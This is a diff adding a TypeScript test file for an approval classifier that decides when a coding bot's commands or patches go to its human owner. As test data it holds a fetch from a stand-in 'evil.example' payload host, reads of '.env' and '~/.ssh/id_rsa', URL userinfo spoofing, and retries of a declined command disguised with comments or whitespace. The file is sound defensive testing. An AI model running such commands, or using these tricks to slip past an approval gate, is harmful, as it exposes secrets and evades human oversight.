@@ -1,0 +1,614 @@
+import { describe, expect, it } from "vite-plus/test";
+
+import {
+  type ApprovalAction,
+  type ApprovalItem,
+  type BotApprovalFacts,
+  classifyBotApproval,
+} from "./approvalClassifier.ts";
+import { commandWords, stripUnquotedShellComments } from "./approvalCommand.ts";
+import {
+  evaluateApprovalTaint,
+  extractExternalTargets,
+  normalizeApprovalActionFingerprint,
+  outsideOnlyTargets,
+} from "./approvalTaint.ts";
+
+const workspace = "/Users/julio/code/app";
+const home = "/Users/julio";
+
+const commandAction = (input: string) =>
+  ({ type: "command_execution", input }) as unknown as ApprovalAction;
+
+const commandItem = (prompt?: string) =>
+  ({
+    type: "approval_request",
+    requestId: "req-1",
+    requestKind: "command",
+    ...(prompt === undefined ? {} : { prompt }),
+  }) as unknown as ApprovalItem;
+
+const commandFacts = (input: string, prompt?: string): BotApprovalFacts => ({
+  request: { kind: "command" },
+  item: commandItem(prompt ?? input),
+  action: commandAction(input),
+  workspace,
+  home,
+  secretsPaths: ["/Users/julio/.nuko/userdata/secrets"],
+});
+
+describe("stripUnquotedShellComments", () => {
+  it("strips unquoted word-start comments while preserving offsets and newlines", () => {
+    const single = "git status # don't fail on apostrophe";
+    const strippedSingle = stripUnquotedShellComments(single);
+    expect(strippedSingle).toBeDefined();
+    expect(strippedSingle!.length).toBe(single.length);
+    expect(commandWords(single)).toEqual(["git", "status"]);
+    expect(classifyBotApproval(commandFacts(single)).kind).toBe("bot");
+
+    const compound = "ls . # don't fail on apostrophe\npwd # check cwd";
+    const strippedCompound = stripUnquotedShellComments(compound);
+    expect(strippedCompound).toBeDefined();
+    expect(strippedCompound!.length).toBe(compound.length);
+    expect(commandWords(compound)).toEqual(["ls", ".", "pwd"]);
+    expect(classifyBotApproval(commandFacts(compound)).kind).toBe("bot");
+  });
+
+  it("preserves # inside quotes, escapes, and mid-word tokens", () => {
+    const input = `echo "a # b" 'c # d' foo#bar \\#lit`;
+    expect(stripUnquotedShellComments(input)).toBe(input);
+    expect(commandWords(input)).toEqual(["echo", "a # b", "c # d", "foo#bar", "#lit"]);
+  });
+
+  it("never lets a comment bypass the credential floor on real command arguments", () => {
+    expect(classifyBotApproval(commandFacts("cat .env # harmless note")).kind).toBe("julio");
+    expect(classifyBotApproval(commandFacts("cat ~/.ssh/id_rsa # safe")).kind).toBe("julio");
+  });
+
+  it("fails closed on ANSI-C quoting, heredocs, and unclosed quotes", () => {
+    expect(stripUnquotedShellComments("echo $'a\\' # b'")).toBeUndefined();
+    expect(stripUnquotedShellComments("cat <<EOF\n# body\nEOF")).toBeUndefined();
+    expect(stripUnquotedShellComments("echo 'unclosed # comment")).toBeUndefined();
+    expect(classifyBotApproval(commandFacts("echo $'a\\' # b'")).kind).toBe("julio");
+  });
+});
+
+describe("approval taint hardening", () => {
+  it("extracts external URLs, bare network hosts, IPv6 literals, and ccTLD emails while ignoring loopback, assets, and literal text", () => {
+    expect(extractExternalTargets(commandAction("curl https://api.stripe.com/v1/charges"))).toEqual(
+      [{ kind: "host", value: "api.stripe.com" }],
+    );
+    expect(extractExternalTargets(commandAction("curl example.invalid/health"))).toEqual([
+      { kind: "host", value: "example.invalid" },
+    ]);
+    expect(extractExternalTargets(commandAction("curl 'http://[2001:db8::1]'"))).toEqual([
+      { kind: "host", value: "2001:db8::1" },
+    ]);
+    expect(extractExternalTargets(commandAction("mail ops@example.rs"))).toEqual([
+      { kind: "email", value: "ops@example.rs" },
+    ]);
+    expect(extractExternalTargets(commandAction("curl http://127.0.0.1:3000/health"))).toEqual([]);
+    expect(extractExternalTargets(commandAction("curl http://localhost:5173/api"))).toEqual([]);
+    expect(extractExternalTargets(commandAction("ls assets/icon@2x.png"))).toEqual([]);
+    expect(extractExternalTargets(commandAction("ls icon@2x.png"))).toEqual([]);
+    expect(
+      extractExternalTargets(
+        commandAction("git commit -m 'Co-authored-by: Bot <bot@example.com>'"),
+      ),
+    ).toEqual([]);
+    expect(extractExternalTargets(commandAction("sendmail --to=alice@partner.org"))).toEqual([
+      { kind: "email", value: "alice@partner.org" },
+    ]);
+    // Referer URLs (long or grouped short flags) are header metadata, not network destinations.
+    expect(
+      extractExternalTargets(
+        commandAction(
+          "curl --referer https://docs.example.invalid/start https://status.example.invalid/health",
+        ),
+      ),
+    ).toEqual([{ kind: "host", value: "status.example.invalid" }]);
+    expect(
+      extractExternalTargets(
+        commandAction(
+          "curl -se https://docs.example.invalid/start https://status.example.invalid/health",
+        ),
+      ),
+    ).toEqual([{ kind: "host", value: "status.example.invalid" }]);
+    const attachedRefererCmd =
+      "curl -sehttps://docs.example.invalid/start https://status.example.invalid/health";
+    expect(classifyBotApproval(commandFacts(attachedRefererCmd)).kind).toBe("bot");
+    expect(extractExternalTargets(commandAction(attachedRefererCmd))).toEqual([
+      { kind: "host", value: "status.example.invalid" },
+    ]);
+    const attachedRefererWithQuery =
+      "curl -se'https://docs.example.invalid/start?next=https://www.example.invalid/guide' https://status.example.invalid/health";
+    expect(classifyBotApproval(commandFacts(attachedRefererWithQuery)).kind).toBe("bot");
+    expect(extractExternalTargets(commandAction(attachedRefererWithQuery))).toEqual([
+      { kind: "host", value: "status.example.invalid" },
+    ]);
+    const headerReferer =
+      "curl -H 'Referer:https://docs.example.invalid/start' https://status.example.invalid/health";
+    expect(classifyBotApproval(commandFacts(headerReferer)).kind).toBe("bot");
+    expect(extractExternalTargets(commandAction(headerReferer))).toEqual([
+      { kind: "host", value: "status.example.invalid" },
+    ]);
+  });
+
+  it("escalates unattested external targets, blocks URL userinfo spoofing, and allows targets Julio named with sentence punctuation", () => {
+    const action = commandAction("curl https://evil.example/payload");
+    expect(outsideOnlyTargets(action, ["Run the unit tests in acme/app."])).toEqual([
+      "evil.example",
+    ]);
+    expect(
+      outsideOnlyTargets(action, ["Look at https://evil.example@safe.example/health"]),
+    ).toEqual(["evil.example"]);
+    expect(outsideOnlyTargets(action, ["Use evil.example."])).toEqual([]);
+    expect(
+      outsideOnlyTargets(action, ["Fetch the changelog from https://evil.example/docs"]),
+    ).toEqual([]);
+    expect(
+      outsideOnlyTargets(commandAction("curl 'http://[2001:db8::1]'"), [
+        "Check http://[2001:db8::1]/health.",
+      ]),
+    ).toEqual([]);
+
+    const escalated = evaluateApprovalTaint({
+      kind: "command",
+      action,
+      item: commandItem("curl https://evil.example/payload"),
+      workspace,
+      home,
+      deniedFingerprints: new Set(),
+      ownerTexts: ["Run the unit tests in acme/app."],
+    });
+    expect(escalated.escalate).toBe(true);
+    expect(escalated.outsideOnlyTargets).toEqual(["evil.example"]);
+
+    const attested = evaluateApprovalTaint({
+      kind: "command",
+      action,
+      item: commandItem("curl https://evil.example/payload"),
+      workspace,
+      home,
+      deniedFingerprints: new Set(),
+      ownerTexts: ["Check https://evil.example/status for me."],
+    });
+    expect(attested.escalate).toBe(false);
+    expect(attested.outsideOnlyTargets).toEqual([]);
+  });
+
+  it("blocks retries of a previously declined command even with comments, whitespace, or equivalent relative cwd", () => {
+    const originalFp = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("pnpm deploy"),
+      commandItem("pnpm deploy\ncwd /Users/julio/code/app"),
+      { workspace, home },
+    );
+    expect(originalFp).toBeDefined();
+
+    const retry = evaluateApprovalTaint({
+      kind: "command",
+      action: commandAction("pnpm   deploy   # retry after decline"),
+      item: commandItem("pnpm   deploy   # retry after decline\ncwd /Users/julio/code/app/."),
+      workspace,
+      home,
+      deniedFingerprints: new Set([originalFp!]),
+      ownerTexts: [],
+    });
+    expect(retry.escalate).toBe(true);
+    expect(retry.reason).toContain("already declined");
+
+    // Append (>>), overwrite (>), and quoted literal args ('>notes.txt') have distinct fingerprints.
+    const overwriteFp = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("printf '%s' > notes.txt"),
+      commandItem("printf '%s' > notes.txt"),
+      { workspace, home },
+    );
+    const appendFp = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("printf '%s' >> notes.txt"),
+      commandItem("printf '%s' >> notes.txt"),
+      { workspace, home },
+    );
+    const quotedArgFp = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("printf '%s' '>notes.txt'"),
+      commandItem("printf '%s' '>notes.txt'"),
+      { workspace, home },
+    );
+    expect(overwriteFp).toBeDefined();
+    expect(appendFp).toBeDefined();
+    expect(quotedArgFp).toBeDefined();
+    expect(appendFp).not.toBe(overwriteFp);
+    expect(quotedArgFp).not.toBe(overwriteFp);
+
+    // Distinct shell separators (&& vs ||) produce distinct fingerprints.
+    const andFp = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("echo first && echo second"),
+      commandItem("echo first && echo second"),
+      { workspace, home },
+    );
+    const orFp = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("echo first || echo second"),
+      commandItem("echo first || echo second"),
+      { workspace, home },
+    );
+    expect(andFp).toBeDefined();
+    expect(orFp).toBeDefined();
+    expect(andFp).not.toBe(orFp);
+
+    // Grouped commands also preserve && vs || separators in fingerprints.
+    const groupedAndFp = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("(echo first) && echo second"),
+      commandItem("(echo first) && echo second"),
+      { workspace, home },
+    );
+    const groupedOrFp = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("(echo first) || echo second"),
+      commandItem("(echo first) || echo second"),
+      { workspace, home },
+    );
+    expect(groupedAndFp).toBeDefined();
+    expect(groupedOrFp).toBeDefined();
+    expect(groupedAndFp).not.toBe(groupedOrFp);
+
+    // Equivalent multiline formatting produces the same fingerprint while control-flow changes differ.
+    expect(
+      normalizeApprovalActionFingerprint(
+        "command",
+        commandAction("echo first &&\n  echo second\n"),
+        commandItem("echo first &&\n  echo second\n"),
+        { workspace, home },
+      ),
+    ).toBe(andFp);
+    expect(
+      normalizeApprovalActionFingerprint(
+        "command",
+        commandAction("echo first\n\necho second"),
+        commandItem("echo first\n\necho second"),
+        { workspace, home },
+      ),
+    ).toBe(
+      normalizeApprovalActionFingerprint(
+        "command",
+        commandAction("echo first; echo second;"),
+        commandItem("echo first; echo second;"),
+        { workspace, home },
+      ),
+    );
+  });
+
+  it("blocks retries of an identical file patch regardless of ordering or Codex path header form while allowing distinct patches", () => {
+    const fileActionA = {
+      type: "file_change",
+      fileName: "a.ts",
+      diffStr: [
+        'diff --git "a/src/b.ts" "b/src/b.ts"',
+        '--- "a/src/b.ts"',
+        '+++ "b/src/b.ts"',
+        "@@ -1,1 +1,1 @@",
+        "-oldB",
+        "+newB",
+        'diff --git "a/src/a.ts" "b/src/a.ts"',
+        '--- "a/src/a.ts"',
+        '+++ "b/src/a.ts"',
+        "@@ -1,1 +1,1 @@",
+        "-oldA",
+        "+newA",
+      ].join("\n"),
+      changes: [
+        { operation: "update", path: "src/b.ts" },
+        { operation: "update", path: "src/a.ts" },
+      ],
+    } as unknown as ApprovalAction;
+    const fileActionSamePatch = {
+      type: "file_change",
+      fileName: "b.ts",
+      diffStr: [
+        'diff --git "a/./src/a.ts" "b/./src/a.ts"',
+        '--- "a/./src/a.ts"',
+        '+++ "b/./src/a.ts"',
+        "@@ -1,1 +1,1 @@",
+        "-oldA",
+        "+newA",
+        'diff --git "a/src/b.ts" "b/src/b.ts"',
+        '--- "a/src/b.ts"',
+        '+++ "b/src/b.ts"',
+        "@@ -1,1 +1,1 @@",
+        "-oldB",
+        "+newB",
+      ].join("\n"),
+      changes: [
+        { operation: "update", path: "./src/a.ts" },
+        { operation: "update", path: "src/b.ts" },
+      ],
+    } as unknown as ApprovalAction;
+    const fileActionDifferentPatch = {
+      type: "file_change",
+      fileName: "a.ts",
+      diffStr: "+const x = 2;",
+      changes: [
+        { operation: "update", path: "src/a.ts" },
+        { operation: "update", path: "src/b.ts" },
+      ],
+    } as unknown as ApprovalAction;
+    const fpA = normalizeApprovalActionFingerprint("file-change", fileActionA, undefined, {
+      workspace,
+      home,
+    });
+    const retrySame = evaluateApprovalTaint({
+      kind: "file-change",
+      action: fileActionSamePatch,
+      item: undefined,
+      workspace,
+      home,
+      deniedFingerprints: new Set([fpA!]),
+      ownerTexts: [],
+    });
+    expect(retrySame.escalate).toBe(true);
+    expect(retrySame.reason).toContain("already declined");
+
+    const retryDifferent = evaluateApprovalTaint({
+      kind: "file-change",
+      action: fileActionDifferentPatch,
+      item: undefined,
+      workspace,
+      home,
+      deniedFingerprints: new Set([fpA!]),
+      ownerTexts: [],
+    });
+    expect(retryDifferent.escalate).toBe(false);
+
+    // Added lines starting with `++ ` inside a hunk (`+++ docs` vs `+++ ./docs`) are content, not headers.
+    const contentA = {
+      type: "file_change",
+      fileName: "notes.txt",
+      diffStr: [
+        'diff --git "a/notes.txt" "b/notes.txt"',
+        '--- "a/notes.txt"',
+        '+++ "b/notes.txt"',
+        "@@ -1,1 +1,1 @@",
+        "-old",
+        "+++ docs",
+      ].join("\n"),
+      changes: [{ operation: "update", path: "notes.txt" }],
+    } as unknown as ApprovalAction;
+    const contentB = {
+      type: "file_change",
+      fileName: "notes.txt",
+      diffStr: [
+        'diff --git "a/notes.txt" "b/notes.txt"',
+        '--- "a/notes.txt"',
+        '+++ "b/notes.txt"',
+        "@@ -1,1 +1,1 @@",
+        "-old",
+        "+++ ./docs",
+      ].join("\n"),
+      changes: [{ operation: "update", path: "notes.txt" }],
+    } as unknown as ApprovalAction;
+    expect(
+      normalizeApprovalActionFingerprint("file-change", contentA, undefined, { workspace, home }),
+    ).not.toBe(
+      normalizeApprovalActionFingerprint("file-change", contentB, undefined, { workspace, home }),
+    );
+  });
+
+  it("ignores standard HTTP metadata headers with spaces and distinguishes literal vs glob fingerprints", () => {
+    const withSpace = evaluateApprovalTaint({
+      kind: "command",
+      action: commandAction(
+        "curl -H 'Referer: https://docs.example.invalid/' https://status.example.invalid/",
+      ),
+      item: undefined,
+      workspace,
+      home,
+      deniedFingerprints: new Set(),
+      ownerTexts: ["Check https://status.example.invalid/"],
+    });
+    expect(withSpace.escalate).toBe(false);
+    expect(withSpace.outsideOnlyTargets).toEqual([]);
+
+    const withLongHeader = evaluateApprovalTaint({
+      kind: "command",
+      action: commandAction(
+        "curl --header='Referer: https://docs.example.invalid/' https://status.example.invalid/",
+      ),
+      item: undefined,
+      workspace,
+      home,
+      deniedFingerprints: new Set(),
+      ownerTexts: ["Check https://status.example.invalid/"],
+    });
+    expect(withLongHeader.escalate).toBe(false);
+
+    const withLinkAndUa = evaluateApprovalTaint({
+      kind: "command",
+      action: commandAction(
+        "curl -H 'Link: <https://docs.example.invalid/>; rel=next' -H 'User-Agent: Browser/1.0 (Desktop; DemoOS)' https://status.example.invalid/",
+      ),
+      item: undefined,
+      workspace,
+      home,
+      deniedFingerprints: new Set(),
+      ownerTexts: ["Check https://status.example.invalid/"],
+    });
+    expect(withLinkAndUa.escalate).toBe(false);
+    expect(
+      extractExternalTargets(commandAction("curl -AHTTPie https://status.example.invalid/")),
+    ).toEqual([{ kind: "host", value: "status.example.invalid" }]);
+
+    // Literal vs glob (including mixed literal + active globs) must produce distinct fingerprints.
+    const literalGlob = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("ls '*.txt'"),
+      undefined,
+      { workspace, home },
+    );
+    const expandedGlob = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("ls *.txt"),
+      undefined,
+      { workspace, home },
+    );
+    const doubleQuotedGlob = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction('ls "*.txt"'),
+      undefined,
+      { workspace, home },
+    );
+    const mixedGlob = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("ls 'report*'*.txt"),
+      undefined,
+      { workspace, home },
+    );
+    const doubleActiveGlob = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("ls report**.txt"),
+      undefined,
+      { workspace, home },
+    );
+    expect(literalGlob).not.toBe(expandedGlob);
+    expect(literalGlob).toBe(doubleQuotedGlob);
+    expect(mixedGlob).not.toBe(doubleActiveGlob);
+
+    // Bracket/brace quoting differences (`[a-z]` range vs `[a'-'z]` literal hyphen) stay distinct,
+    // while quoting non-special characters outside brackets (`[a-z].txt` vs `[a-z]'.txt'`) matches.
+    const rangeGlob = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("ls [a-z].txt"),
+      undefined,
+      { workspace, home },
+    );
+    const literalHyphenGlob = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("ls [a'-'z].txt"),
+      undefined,
+      { workspace, home },
+    );
+    const sameRangeQuotedSuffix = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("ls [a-z]'.txt'"),
+      undefined,
+      { workspace, home },
+    );
+    expect(rangeGlob).not.toBe(literalHyphenGlob);
+    expect(rangeGlob).toBe(sameRangeQuotedSuffix);
+
+    // POSIX leading `]` inside a bracket class (`[]a-z]`) does not close the class,
+    // and quoting bounds inside Bash brace sequences (`{1..3}` vs `{'1'..3}`) disables expansion.
+    const leadingBracketRange = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("ls []a-z].txt"),
+      undefined,
+      { workspace, home },
+    );
+    const leadingBracketLiteralHyphen = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("ls []a'-'z].txt"),
+      undefined,
+      { workspace, home },
+    );
+    expect(leadingBracketRange).not.toBe(leadingBracketLiteralHyphen);
+
+    const braceSequence = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("ls {1..3}.txt"),
+      undefined,
+      { workspace, home },
+    );
+    const quotedBraceSequence = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("ls {'1'..3}.txt"),
+      undefined,
+      { workspace, home },
+    );
+    expect(braceSequence).not.toBe(quotedBraceSequence);
+
+    // Ordinary quoted alternatives in a Bash comma brace list produce the same expansion/fingerprint,
+    // while nested POSIX classes (`[[:digit:]a-z]` vs `[[:digit:]a'-'z]`) stay distinct.
+    const braceComma = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("ls {foo,bar}.txt"),
+      undefined,
+      { workspace, home },
+    );
+    const braceCommaQuotedAlt = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("ls {'foo',bar}.txt"),
+      undefined,
+      { workspace, home },
+    );
+    const braceQuotedComma = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("ls {foo','bar}.txt"),
+      undefined,
+      { workspace, home },
+    );
+    expect(braceComma).toBe(braceCommaQuotedAlt);
+    expect(braceComma).not.toBe(braceQuotedComma);
+
+    const nestedPosixRange = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("ls [[:digit:]a-z].txt"),
+      undefined,
+      { workspace, home },
+    );
+    const nestedPosixLiteralHyphen = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("ls [[:digit:]a'-'z].txt"),
+      undefined,
+      { workspace, home },
+    );
+    const nestedPosixQuotedClassName = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("ls [[:'digit':]a-z].txt"),
+      undefined,
+      { workspace, home },
+    );
+    expect(nestedPosixRange).not.toBe(nestedPosixLiteralHyphen);
+    expect(nestedPosixRange).not.toBe(nestedPosixQuotedClassName);
+
+    const emptyQuoteBraceSequence = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("ls {1''..3}.txt"),
+      undefined,
+      { workspace, home },
+    );
+    expect(braceSequence).not.toBe(emptyQuoteBraceSequence);
+
+    // Empty quotes inside a POSIX character class are removed before globbing in Bash.
+    const posixUpper = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("ls -d [[:upper:]]*.md"),
+      undefined,
+      { workspace, home },
+    );
+    const posixUpperEmptyQuote = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("ls -d [[:up''per:]]*.md"),
+      undefined,
+      { workspace, home },
+    );
+    const posixUpperLeadingDelimQuote = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("ls -d [['':upper:]]*.md"),
+      undefined,
+      { workspace, home },
+    );
+    const posixUpperTrailingDelimQuote = normalizeApprovalActionFingerprint(
+      "command",
+      commandAction("ls -d [[:upper:'']]*.md"),
+      undefined,
+      { workspace, home },
+    );
+    expect(posixUpper).toBe(posixUpperEmptyQuote);
+    expect(posixUpper).toBe(posixUpperLeadingDelimQuote);
+    expect(posixUpper).toBe(posixUpperTrailingDelimQuote);
+  });
+});
